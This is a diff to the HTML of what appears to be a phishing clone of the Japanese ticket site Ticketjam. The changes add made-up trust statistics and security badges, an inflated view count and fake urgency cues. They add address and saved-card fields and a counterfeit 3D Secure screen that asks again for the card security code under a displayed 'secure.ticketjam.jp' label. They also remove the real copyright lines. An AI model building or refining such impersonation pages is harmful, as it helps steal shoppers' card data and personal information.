+.jumpbar{position:fixed;bottom:64px;left:0;right:0;z-index:54;display:flex;justify-content:center;gap:8px;pointer-events:none}
+.jumpbar button{pointer-events:auto;background:#333;color:#fff;border:none;border-radius:20px;padding:7px 14px;font-size:11.5px;font-weight:800;cursor:pointer;opacity:.92}
 </style>
 </head>
 <body>
 
-<div id="errbar"></div>
-<div id="popbar"><button class="cl" id="pop-cl">✕</button><b>⚠ ポップアップがブロックされました</b><br>カード会社の本人認証画面が開けませんでした。「許可する」を選んで再試行してください。</div>
+<div id="errbar" role="alert" aria-live="assertive"></div>
+<div id="popbar"><button class="cl" id="pop-cl" aria-label="閉じる">✕</button><b>⚠ ポップアップがブロックされました</b><br>カード会社の本人認証画面が開けませんでした。「許可する」を選んで再試行してください。</div>
 
 <header>
   <div class="hd">
-    <div class="logo" data-act="to" data-to="ticket">
-      <span class="lg-img" role="img" aria-label="チケジャム"></span>
-    </div>
+    <div class="logo" data-act="to" data-to="ticket" aria-label="チケジャム トップ"><span class="lg-img" role="img" aria-label="チケジャム"></span></div>
     <div class="sp"></div>
     <a class="hd-btn" data-act="to" data-to="login">ログイン</a>
     <a class="hd-btn" data-act="to" data-to="register">新規登録</a>
-    <button class="bell" data-act="bell">🔔<b>3</b></button>
-    <button class="av" data-act="to" data-to="login">🐸</button>
-    <button class="burger" data-act="to" data-to="menu">☰</button>
+    <button class="bell" data-act="to" data-to="notice" aria-label="通知">🔔<b id="bell-n">3</b></button>
+    <button class="av" data-act="to" data-to="mypage" aria-label="マイページ">🐸</button>
+    <button class="burger" data-act="to" data-to="menu" aria-label="メニュー">☰</button>
   </div>
 </header>
 
@@ -414,14 +470,20 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 
   <section id="v-ticket" class="view on">
     <div class="searchrow">
-      <div class="bx"><span>🔍</span><input id="q" placeholder="アーティスト名、公演名で検索"></div>
+      <div class="bx"><span aria-hidden="true">🔍</span><input id="q" placeholder="アーティスト名、公演名で検索" aria-label="検索"></div>
       <button class="go" data-act="search">検索</button>
     </div>
     <div class="acts">
       <button class="g" data-act="to" data-to="sell">出品する</button>
       <button class="o" data-act="to" data-to="request">リクエストする</button>
     </div>
-    <div class="crumb">トップ › ライブ・コンサート（国内） › <span data-bind="crumb"></span></div>
+    <div class="stats-bar">
+      <div class="s"><b>1,284万</b><span>累計取引件数</span></div>
+      <div class="s"><b>623万</b><span>会員数</span></div>
+      <div class="s"><b>98.4%</b><span>取引満足度</span></div>
+    </div>
+    <div class="secb"><b>🔒 SSL暗号化通信</b>　<b>PCIDSS準拠</b>　<b>本人確認済み出品者のみ</b></div>
+    <div class="crumb"><a data-act="to" data-to="ticket">トップ</a> › <a data-act="to" data-to="search">ライブ・コンサート（国内）</a> › <span data-bind="crumb"></span></div>
 
     <div class="banner" data-act="campaign">
       <div class="tag">初回購入<br>限定!</div>
@@ -457,7 +519,7 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
       <button data-act="cheaper">📋 値下げ依頼をする</button>
     </div>
 
-    <div class="meta"><span>👁 0件の閲覧</span><span>🕐 7分前</span></div>
+    <div class="meta"><span>👁 <span id="viewcnt">12,847</span>件の閲覧</span><span>🕐 7分前</span></div>
 
     <div class="tabs">
       <button class="on" data-act="tab" data-t="info">チケット情報</button>
@@ -498,12 +560,11 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 
       <button class="btn-order" data-act="order">ご注文手続きへ</button>
 
-      <div class="refund">
-        <img src="IMG_20261224_015042.jpg" alt="万が一チケットが届かない場合は全額返金します">
-      </div>
+      <div class="refund"><img src="IMG_20261224_015042.jpg" alt="万が一チケットが届かない場合は全額返金します"></div>
 
       <div class="links">
         <a data-act="flow">ご注文の流れについて</a>
+        <a data-act="to" data-to="safety">安心して取引するために</a>
         <a data-act="report2">不適切なチケットの報告</a>
         <a data-act="forbid">チケジャムでの禁止事項</a>
       </div>
@@ -531,9 +592,7 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 
     <div class="sec">
       <h2>チケジャムが安心・安全な理由</h2>
-      <div class="assure-img">
-        <img src="IMG_20261224_015015.jpg" alt="万が一、届かない場合は全額返金します">
-      </div>
+      <div class="assure-img"><img src="IMG_20261224_015015.jpg" alt="万が一、届かない場合は全額返金します"></div>
     </div>
 
     <div class="rel">
@@ -558,14 +617,13 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 
     <div class="notice-gray">不正転売目的でのチケット購入・販売は固くお断りさせて頂きます。</div>
     <div class="sns"><span>f</span><span>🐦</span></div>
-    <div class="copy">©2018 Ticketjam Inc. 複製及び無断転載禁止</div>
 
     <div class="sticky"><button data-act="order">ご注文手続きへ</button></div>
   </section>
 
   <section id="v-search" class="view">
     <div class="searchrow">
-      <div class="bx"><span>🔍</span><input id="q2" placeholder="アーティスト名、公演名で検索"></div>
+      <div class="bx"><span aria-hidden="true">🔍</span><input id="q2" placeholder="アーティスト名、公演名で検索" aria-label="検索"></div>
       <button class="go" data-act="search2">検索</button>
     </div>
     <div class="result-hero"><div class="kw" id="rs-kw">「」の検索結果</div><div class="cnt" id="rs-cnt"></div></div>
@@ -578,7 +636,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     </div>
     <div id="rs-list"></div>
     <div class="notice-gray">不正転売目的でのチケット購入・販売は固くお断りさせて頂きます。</div>
-    <div class="copy">©2018 Ticketjam Inc. 複製及び無断転載禁止</div>
     <div class="sticky"><button data-act="to" data-to="request">リクエストする</button></div>
   </section>
 
@@ -597,9 +654,7 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
         <div class="sumline"><span>出品手数料（10%）</span><b id="se-fee">-</b></div>
         <div class="sumline"><span>振込予定額</span><b id="se-net">-</b></div>
         <label>席種</label>
-        <select id="se-seat">
-          <option>指定席ランダム</option><option>指定席</option><option>着席指定</option><option>アリーナ</option><option>スタンド</option><option>立ち見</option>
-        </select>
+        <select id="se-seat"><option>指定席ランダム</option><option>指定席</option><option>着席指定</option><option>アリーナ</option><option>スタンド</option><option>立ち見</option></select>
         <label>説明文の定型文</label>
         <select id="se-desc"></select>
         <div class="prebox" id="se-desc-prev"></div>
@@ -613,30 +668,22 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="pg">
       <h2>チケットをリクエストする</h2>
       <p class="sub">欲しい公演を登録すると、出品されたときに通知が届きます。</p>
-      <label>公演名</label>
-      <input id="rq-title" placeholder="例）〇〇 ドームツアー 大阪公演">
-      <label>会場</label>
-      <input id="rq-place" placeholder="例）京セラドーム大阪">
+      <label>公演名</label><input id="rq-title" placeholder="例）〇〇 ドームツアー 大阪公演">
+      <label>会場</label><input id="rq-place" placeholder="例）京セラドーム大阪">
       <label>希望時期</label>
       <div class="grid"><input id="rq-from" type="date"><input id="rq-to" type="date"></div>
-      <label>希望価格（1枚あたり・任意）</label>
-      <input id="rq-price" type="number" inputmode="numeric" placeholder="30000">
+      <label>希望価格（1枚あたり・任意）</label><input id="rq-price" type="number" inputmode="numeric" placeholder="30000">
       <label>希望枚数</label>
       <div class="chiprow" id="rq-qty">
-        <button data-act="rq-qty" data-v="1" class="on">1枚</button>
-        <button data-act="rq-qty" data-v="2">2枚</button>
-        <button data-act="rq-qty" data-v="3">3枚</button>
-        <button data-act="rq-qty" data-v="4">4枚以上</button>
+        <button data-act="rq-qty" data-v="1" class="on">1枚</button><button data-act="rq-qty" data-v="2">2枚</button>
+        <button data-act="rq-qty" data-v="3">3枚</button><button data-act="rq-qty" data-v="4">4枚以上</button>
       </div>
       <label>備考（任意）</label>
       <textarea id="rq-note" style="min-height:80px" placeholder="座席の希望や連絡事項など（外部連絡先は記載しない）"></textarea>
       <button class="btn-red" data-act="request-post">リクエストを登録する</button>
       <div id="rq-done" style="display:none">
-        <div class="req-card">
-          <div class="lbl">登録内容</div>
-          <div id="rq-summary"></div>
-          <div class="lbl" style="margin-top:8px">※条件に合うチケットが出品されると通知します</div>
-        </div>
+        <div class="req-card"><div class="lbl">登録内容</div><div id="rq-summary"></div>
+        <div class="lbl" style="margin-top:8px">※条件に合うチケットが出品されると通知します</div></div>
       </div>
       <button class="btn-gray sm" data-act="to" data-to="ticket">戻る</button>
     </div>
@@ -665,15 +712,13 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   </section>
 
   <section id="v-mail" class="view">
-    <div class="lgwrap">
-      <div class="card">
-        <h2 style="font-size:17px;text-align:center;margin:0 0 10px">メールアドレスでログイン</h2>
-        <label>メールアドレス</label><input id="lg-mail2" type="email" placeholder="（例） example@ticketjam.jp">
-        <label>パスワード</label><input id="lg-pass2" type="password" placeholder="パスワード">
-        <button class="btn-red" data-act="login2">ログインする</button>
-        <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
-      </div>
-    </div>
+    <div class="lgwrap"><div class="card">
+      <h2 style="font-size:17px;text-align:center;margin:0 0 10px">メールアドレスでログイン</h2>
+      <label>メールアドレス</label><input id="lg-mail2" type="email" placeholder="（例） example@ticketjam.jp">
+      <label>パスワード</label><input id="lg-pass2" type="password" placeholder="パスワード">
+      <button class="btn-red" data-act="login2">ログインする</button>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div></div>
   </section>
 
   <section id="v-prov" class="view">
@@ -703,42 +748,36 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   </section>
 
   <section id="v-phone" class="view">
-    <div class="lgwrap">
-      <div class="card">
-        <h2 style="font-size:17px;text-align:center;margin:0 0 10px">電話番号でログイン</h2>
-        <label>電話番号</label><input id="ph-num" type="tel" placeholder="09012345678">
-        <button class="btn-red" data-act="phone-go">次へ</button>
-        <button class="btn-gray sm" data-act="to" data-to="other">戻る</button>
-      </div>
-    </div>
+    <div class="lgwrap"><div class="card">
+      <h2 style="font-size:17px;text-align:center;margin:0 0 10px">電話番号でログイン</h2>
+      <label>電話番号</label><input id="ph-num" type="tel" placeholder="09012345678">
+      <button class="btn-red" data-act="phone-go">次へ</button>
+      <button class="btn-gray sm" data-act="to" data-to="other">戻る</button>
+    </div></div>
   </section>
 
   <section id="v-register" class="view">
-    <div class="lgwrap">
-      <div class="card">
-        <h2 style="font-size:17px;text-align:center;margin:0 0 10px">新規会員登録</h2>
-        <label>メールアドレス</label><input id="rg-mail" type="email" placeholder="（例） example@ticketjam.jp">
-        <label>パスワード</label><input id="rg-pass" type="password" placeholder="8文字以上">
-        <label>パスワード（確認）</label><input id="rg-pass2" type="password" placeholder="もう一度入力">
-        <label>ニックネーム</label><input id="rg-name" placeholder="（例） やまだ">
-        <div class="check"><input type="checkbox" id="rg-agree"><span>利用規約・プライバシーポリシーに同意する</span></div>
-        <button class="btn-red" data-act="register">登録する</button>
-        <button class="btn-gray sm" data-act="to" data-to="login">すでにアカウントをお持ちの方</button>
-      </div>
-    </div>
+    <div class="lgwrap"><div class="card">
+      <h2 style="font-size:17px;text-align:center;margin:0 0 10px">新規会員登録</h2>
+      <label>メールアドレス</label><input id="rg-mail" type="email" placeholder="（例） example@ticketjam.jp">
+      <label>パスワード</label><input id="rg-pass" type="password" placeholder="8文字以上">
+      <label>パスワード（確認）</label><input id="rg-pass2" type="password" placeholder="もう一度入力">
+      <label>ニックネーム</label><input id="rg-name" placeholder="（例） やまだ">
+      <div class="check"><input type="checkbox" id="rg-agree"><span>利用規約・プライバシーポリシーに同意する</span></div>
+      <button class="btn-red" data-act="register">登録する</button>
+      <button class="btn-gray sm" data-act="to" data-to="login">すでにアカウントをお持ちの方</button>
+    </div></div>
   </section>
 
   <section id="v-other" class="view">
-    <div class="lgwrap">
-      <div class="card">
-        <h2 style="font-size:17px;text-align:center;margin:0 0 10px">その他のログイン方法</h2>
-        <button class="btn-sns" data-act="prov" data-p="facebook">Facebookでログイン</button>
-        <button class="btn-sns" data-act="prov" data-p="x">X（Twitter）でログイン</button>
-        <button class="btn-sns" data-act="prov" data-p="amazon">Amazonでログイン</button>
-        <button class="btn-sns" data-act="to" data-to="phone">電話番号でログイン</button>
-        <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
-      </div>
-    </div>
+    <div class="lgwrap"><div class="card">
+      <h2 style="font-size:17px;text-align:center;margin:0 0 10px">その他のログイン方法</h2>
+      <button class="btn-sns" data-act="prov" data-p="facebook">Facebookでログイン</button>
+      <button class="btn-sns" data-act="prov" data-p="x">X（Twitter）でログイン</button>
+      <button class="btn-sns" data-act="prov" data-p="amazon">Amazonでログイン</button>
+      <button class="btn-sns" data-act="to" data-to="phone">電話番号でログイン</button>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div></div>
   </section>
 
   <section id="v-reset" class="view">
@@ -797,12 +836,15 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="lgwrap"><div class="card">
       <h2 style="font-size:17px;margin:0 0 10px">メニュー</h2>
       <div style="border:1px solid #eee;border-radius:8px;overflow:hidden">
-        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700" data-act="to" data-to="ticket">チケットを探す ›</div>
-        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700" data-act="to" data-to="sell">チケットを売る ›</div>
-        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700" data-act="to" data-to="request">リクエストする ›</div>
-        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700" data-act="to" data-to="register">新規会員登録 ›</div>
-        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700" data-act="to" data-to="help">ヘルプ・お問い合わせ ›</div>
-        <div style="padding:14px;font-weight:700" data-act="to" data-to="login">ログイン ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="ticket">チケットを探す ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="sell">チケットを売る ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="request">リクエストする ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="mypage">マイページ ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="safety">安心して取引するために ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="corporate">法人・団体のご利用 ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="faq">よくある質問 ›</div>
+        <div style="padding:14px;border-bottom:1px solid #f2f2f2;font-weight:700;cursor:pointer" data-act="to" data-to="contact">お問い合わせ ›</div>
+        <div style="padding:14px;font-weight:700;cursor:pointer" data-act="to" data-to="company">運営会社 ›</div>
       </div>
       <button class="btn-gray sm" data-act="to" data-to="ticket">閉じる</button>
     </div></div>
@@ -813,11 +855,24 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="pg">
       <h2>お客様情報の入力</h2>
       <label>お名前</label><input id="by-name" placeholder="（例） 山田 太郎">
+      <div class="puw" id="w-name"></div>
       <label>フリガナ</label><input id="by-kana" placeholder="（例） ヤマダ タロウ">
+      <div class="puw" id="w-kana"></div>
+      <label>郵便番号</label><input id="by-zip" inputmode="numeric" placeholder="（例） 1500002">
+      <div class="puw" id="w-zip"></div>
+      <label>都道府県</label>
+      <select id="by-pref"><option value="">選択してください</option></select>
+      <label>市区町村・番地</label><input id="by-addr" placeholder="（例） 渋谷区渋谷3-12-18">
+      <div class="puw" id="w-addr"></div>
+      <label>建物名・部屋番号（任意）</label><input id="by-bldg" placeholder="（例） 渋谷ビル 7F">
       <label>電話番号</label><input id="by-tel" type="tel" placeholder="（例） 09012345678">
+      <div class="puw" id="w-tel"></div>
       <label>メールアドレス</label><input id="by-mail" type="email" placeholder="（例） example@ticketjam.jp">
+      <div class="puw" id="w-mail"></div>
+      <div class="check"><input type="checkbox" id="by-save"><span>次回のためにこの情報を保存する</span></div>
       <button class="btn-red" data-act="submit-buyer">次へ</button>
       <button class="btn-gray sm" data-act="to" data-to="ticket">戻る</button>
+      <div class="payfoot"><a data-act="to" data-to="terms">利用規約</a><a data-act="to" data-to="privacy">プライバシーポリシー</a><a data-act="to" data-to="tokushoho">特商法表記</a></div>
     </div>
   </section>
 
@@ -833,7 +888,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
         <tr><th>枚数</th><td data-bind="qtyv"></td></tr>
         <tr><th>一枚あたり<br>の値段</th><td class="price"><span data-bind="price"></span> <small>円/枚</small></td></tr>
       </table>
-
       <h3 style="margin-top:18px">あんしん補償プレミアムを追加しますか？</h3>
       <div class="paybox" id="opt-off" data-act="cover" data-v="0" style="padding:14px"><b>補償なし</b></div>
       <div class="paybox" id="opt-on" data-act="cover" data-v="1" style="padding:14px">
@@ -842,17 +896,17 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
         <div style="text-align:right;font-weight:900">+¥330 <small style="color:#999;text-decoration:line-through">¥495</small></div>
       </div>
       <p style="color:var(--red2);font-size:11.5px;font-weight:700">※ご注文確定後は追加できません。</p>
-
       <table class="sum" style="margin-top:14px">
-        <tr><td>チケット（<span data-bind="qtyv"></span>）</td><td data-bind="subtotal"></td></tr>
-        <tr><td>取引手数料</td><td data-bind="fee"></td></tr>
-        <tr><td>決済システム利用料</td><td data-bind="fee2"></td></tr>
+        <tr><td>チケット（<span data-bind="qtyv"></span>）×<span data-bind="price"></span>円</td><td data-bind="subtotal"></td></tr>
+        <tr><td>取引手数料（7.5%）</td><td data-bind="fee"></td></tr>
+        <tr><td>決済システム利用料（3.96%）</td><td data-bind="fee2"></td></tr>
         <tr><td>あんしん補償プレミアム</td><td data-bind="coverv"></td></tr>
         <tr class="tot"><td>合計（税込）</td><td data-bind="total"></td></tr>
       </table>
-
+      <div class="taxline">内消費税相当額 <span data-bind="tax"></span></div>
       <button class="btn-red" data-act="to" data-to="payment">支払方法の選択へ進む</button>
       <button class="btn-gray sm" data-act="to" data-to="buyer">戻る</button>
+      <div class="payfoot"><a data-act="to" data-to="terms">利用規約</a><a data-act="to" data-to="privacy">プライバシーポリシー</a><a data-act="to" data-to="tokushoho">特商法表記</a></div>
     </div>
   </section>
 
@@ -861,62 +915,57 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="pg">
       <h2>支払方法の選択</h2>
       <h3 style="font-size:15px">ご希望の支払方法をお選び下さい</h3>
-
       <div class="paybox" id="pm-card">
         <div class="lg">
-          <svg viewBox="0 0 60 22"><text x="0" y="16" font-family="Arial Black,Arial" font-size="19" font-style="italic" font-weight="900" fill="#1a1f71" letter-spacing="-1">VISA</text><rect x="1" y="18" width="58" height="3" fill="#f7b600"/></svg>
-          <svg viewBox="0 0 44 28"><circle cx="16" cy="10" r="9" fill="#eb001b"/><circle cx="28" cy="10" r="9" fill="#f79e1b"/><text x="22" y="26" text-anchor="middle" font-size="6" font-weight="700" font-family="Arial">mastercard</text></svg>
-          <svg viewBox="0 0 36 26"><rect x="1" y="2" width="10" height="22" rx="3" fill="#0b6fba"/><rect x="13" y="2" width="10" height="22" rx="3" fill="#e5002b"/><rect x="25" y="2" width="10" height="22" rx="3" fill="#00954b"/><text x="6" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">J</text><text x="18" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">C</text><text x="30" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">B</text></svg>
-          <svg viewBox="0 0 36 26"><rect x="1" y="2" width="34" height="22" rx="2" fill="#2e77bc"/><text x="18" y="12" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">AMERICAN</text><text x="18" y="19" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">EXPRESS</text></svg>
-          <svg viewBox="0 0 36 26"><rect x="1" y="2" width="34" height="22" rx="2" fill="#fff" stroke="#0079be" stroke-width="2"/><text x="18" y="12" text-anchor="middle" font-size="4.4" font-weight="900" fill="#0079be" font-family="Arial">Diners Club</text><text x="18" y="19" text-anchor="middle" font-size="3.8" font-weight="700" fill="#0079be" font-family="Arial">INTERNATIONAL</text></svg>
+          <svg viewBox="0 0 60 22" aria-label="VISA"><text x="0" y="16" font-family="Arial Black,Arial" font-size="19" font-style="italic" font-weight="900" fill="#1a1f71" letter-spacing="-1">VISA</text><rect x="1" y="18" width="58" height="3" fill="#f7b600"/></svg>
+          <svg viewBox="0 0 44 28" aria-label="Mastercard"><circle cx="16" cy="10" r="9" fill="#eb001b"/><circle cx="28" cy="10" r="9" fill="#f79e1b"/><text x="22" y="26" text-anchor="middle" font-size="6" font-weight="700" font-family="Arial">mastercard</text></svg>
+          <svg viewBox="0 0 36 26" aria-label="JCB"><rect x="1" y="2" width="10" height="22" rx="3" fill="#0b6fba"/><rect x="13" y="2" width="10" height="22" rx="3" fill="#e5002b"/><rect x="25" y="2" width="10" height="22" rx="3" fill="#00954b"/><text x="6" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">J</text><text x="18" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">C</text><text x="30" y="17" text-anchor="middle" font-size="9" font-weight="900" fill="#fff" font-family="Arial">B</text></svg>
+          <svg viewBox="0 0 36 26" aria-label="AMEX"><rect x="1" y="2" width="34" height="22" rx="2" fill="#2e77bc"/><text x="18" y="12" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">AMERICAN</text><text x="18" y="19" text-anchor="middle" font-size="4.6" font-weight="900" fill="#fff" font-family="Arial">EXPRESS</text></svg>
+          <svg viewBox="0 0 36 26" aria-label="Diners"><rect x="1" y="2" width="34" height="22" rx="2" fill="#fff" stroke="#0079be" stroke-width="2"/><text x="18" y="12" text-anchor="middle" font-size="4.4" font-weight="900" fill="#0079be" font-family="Arial">Diners Club</text></svg>
         </div>
         <div class="fnote">※分割・リボ・ボーナス払いも可能（ご利用状況により異なります）</div>
         <button class="paybtn" data-act="pay" data-pm="card" id="btn-card">クレジットカードでお支払い</button>
         <div style="display:none" id="cd-maint" class="fnote">メンテナンス中</div>
       </div>
-
       <div class="paybox" id="pm-paypay">
-        <div class="lg"><img src="IMG_20261224_034948.jpg" alt="PayPay" class="pp-logo"></div>
+        <div class="lg"><img src="IMG_20261224_034948.jpg" alt="PayPay" class="pp-logo" style="width:120px"></div>
         <button class="paybtn" data-act="pay" data-pm="paypay" id="btn-paypay">PayPayでお支払い</button>
         <div style="display:none" id="pp-maint" class="fnote">メンテナンス中</div>
       </div>
-
       <div class="paybox" id="pm-conv">
         <div class="conv"><b style="color:#0068b7">LAWSON</b><b style="color:#00a040">FamilyMart</b><b style="color:#0b6bb5">MINISTOP</b><b style="color:#e8531f">Secoma</b></div>
         <div class="fnote">※手数料：+1%（税込）</div>
         <button class="paybtn" data-act="pay" data-pm="conv" id="btn-conv">コンビニ決済でお支払い</button>
         <div style="display:none" id="cv-maint" class="fnote">ただいまメンテナンス中</div>
       </div>
-
       <div class="paybox" id="pm-bank">
         <div class="lg">
-          <svg viewBox="0 0 34 26"><path d="M17 1L1 10h32z" fill="#555"/><rect x="4" y="12" width="4" height="9" fill="#555"/><rect x="12" y="12" width="4" height="9" fill="#555"/><rect x="20" y="12" width="4" height="9" fill="#555"/><rect x="28" y="12" width="3" height="9" fill="#555"/><rect x="1" y="22" width="32" height="3" fill="#555"/></svg>
+          <svg viewBox="0 0 34 26" aria-label="銀行"><path d="M17 1L1 10h32z" fill="#555"/><rect x="4" y="12" width="4" height="9" fill="#555"/><rect x="12" y="12" width="4" height="9" fill="#555"/><rect x="20" y="12" width="4" height="9" fill="#555"/><rect x="28" y="12" width="3" height="9" fill="#555"/><rect x="1" y="22" width="32" height="3" fill="#555"/></svg>
           <span style="font-size:15px;font-weight:900">銀行振込</span>
         </div>
         <button class="paybtn" data-act="pay" data-pm="bank" id="btn-bank">銀行振込でお支払い</button>
         <div style="display:none" id="bk-maint" class="fnote">メンテナンス中</div>
       </div>
-
       <h3 style="margin-top:24px">ご購入手続き中のチケット</h3>
       <p class="sub"><span id="watchers">3966</span>人のユーザーが <span data-bind="shortTitle"></span> のチケットを検討しています。</p>
+      <p class="sub" id="holdleft" style="color:var(--red2);font-weight:800"></p>
       <table class="ord">
         <tr><th>公演名</th><td data-bind="title" style="font-weight:800"></td></tr>
         <tr><th>開催日</th><td data-bind="date"></td></tr>
         <tr><th>会場</th><td class="loc">📍 <span data-bind="place"></span></td></tr>
       </table>
-
       <h3>ご注文明細(税込)</h3>
       <table class="sum">
-        <tr><td>チケット(<span data-bind="qtyv"></span>)</td><td data-bind="subtotal"></td></tr>
-        <tr><td>取引手数料</td><td data-bind="fee"></td></tr>
-        <tr><td>決済システム利用料</td><td data-bind="fee2"></td></tr>
+        <tr><td>チケット(<span data-bind="qtyv"></span>)×<span data-bind="price"></span>円</td><td data-bind="subtotal"></td></tr>
+        <tr><td>取引手数料（7.5%）</td><td data-bind="fee"></td></tr>
+        <tr><td>決済システム利用料（3.96%）</td><td data-bind="fee2"></td></tr>
         <tr><td>あんしん補償プレミアム</td><td data-bind="coverv"></td></tr>
         <tr class="tot"><td>合計（税込）</td><td data-bind="total"></td></tr>
       </table>
-
+      <div class="taxline">内消費税相当額 <span data-bind="tax"></span></div>
       <div class="notice-gray" style="margin:16px 0">不正転売目的でのチケット購入・販売は固くお断りさせて頂きます。</div>
-      <div class="sns"><span>f</span><span>🐦</span></div>
       <button class="btn-gray sm" data-act="to" data-to="confirm">戻る</button>
+      <div class="payfoot"><a data-act="to" data-to="terms">利用規約</a><a data-act="to" data-to="privacy">プライバシーポリシー</a><a data-act="to" data-to="tokushoho">特商法表記</a></div>
     </div>
   </section>
 
@@ -933,108 +982,92 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
   <section id="v-card" class="view">
     <div class="pg"><h2>カード情報の入力</h2>
       <p class="sub">お支払い金額 <b data-bind="total"></b></p>
-      <label>カード番号</label><input id="cd-num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456">
-      <div class="grid"><div><label>有効期限</label><input id="cd-exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY"></div><div><label>セキュリティコード</label><input id="cd-cvc" inputmode="numeric" autocomplete="cc-csc" placeholder="123"></div></div>
+      <div id="saved-wrap" style="display:none">
+        <div class="paybox" style="padding:12px">
+          <div style="font-size:12px;font-weight:800;margin-bottom:8px">保存済みのカード</div>
+          <div class="savedcard on" id="saved-card" data-act="use-saved"><span class="rd"></span><span class="num" id="saved-num">**** **** **** 4444</span><span class="ex" id="saved-ex">VISA</span></div>
+          <button class="paybtn" data-act="use-saved-go" id="btn-saved">このカードでお支払い</button>
+        </div>
+        <p class="sub" style="text-align:center;margin:10px 0">または別のカードを入力</p>
+      </div>
+      <label>カード番号</label><input id="cd-num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="23">
+      <div class="puw" id="w-card"></div>
+      <div class="grid"><div><label>有効期限</label><input id="cd-exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="5"></div><div><label>セキュリティコード</label><input id="cd-cvc" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4"></div></div>
+      <div class="puw" id="w-exp"></div>
       <label>カード名義（半角ローマ字）</label><input id="cd-name" autocomplete="cc-name" placeholder="TARO YAMADA">
+      <div class="puw" id="w-cname"></div>
       <img id="cd-brand" alt="" style="height:22px;margin-top:10px;display:none">
       <button class="btn-red" id="btn-card-go" data-act="card-go">このカードで支払う</button>
       <button class="btn-gray sm" data-act="to" data-to="payment">戻る</button>
+      <div class="payfoot"><a data-act="to" data-to="terms">利用規約</a><a data-act="to" data-to="privacy">プライバシーポリシー</a><a data-act="to" data-to="tokushoho">特商法表記</a></div>
     </div>
   </section>
 
   <section id="v-3ds" class="view">
     <div class="sec-bar"><span class="lk">🔒</span>本人認証サービス（3Dセキュア）</div>
     <div class="sec-body">
-      <div class="sec-brand">
-        <span class="bname">チケジャム ご利用分</span>
-        <span id="s3-brand" class="bsvg"></span>
-      </div>
+      <div class="sec-brand"><span class="bname">チケジャム ご利用分</span><span id="s3-brand" class="bsvg"></span></div>
       <div class="sec-lead"><b id="s3-bank">カード発行会社</b> の本人認証を行います。<br>カード裏面に記載の <b>セキュリティコード（3桁）</b> を入力してください。</div>
       <div class="sec-field">
         <label>セキュリティコード</label>
-        <div class="row">
-          <input id="s3-code" inputmode="numeric" maxlength="4" placeholder="•••" class="ph">
-          <button type="button" class="eye" id="s3-eye">👁</button>
-        </div>
+        <div class="row"><input id="s3-code" inputmode="numeric" maxlength="4" placeholder="•••" class="ph"><button type="button" class="eye" id="s3-eye" aria-label="表示切替">👁</button></div>
       </div>
       <div class="sec-amount"><span>お支払い金額</span><b data-bind="total"></b></div>
       <div class="sec-cap">セキュリティのため、コードを3回間違えるとカードが一時ロックされます。</div>
       <div class="sec-chk"><input type="checkbox" id="s3-save"><span>この端末を記憶する（次回から入力を省略）</span></div>
       <button class="sec-submit" id="s3-go" data-act="s3-go">認証する</button>
     </div>
-    <div class="sec-foot">
-      <div class="hostl" id="s3-host">secure.ticketjam.jp</div>
-      接続は暗号化されています。カード情報は当社では保存されません。<br>
-      認証画面が表示されない場合はポップアップの許可をご確認ください。
-    </div>
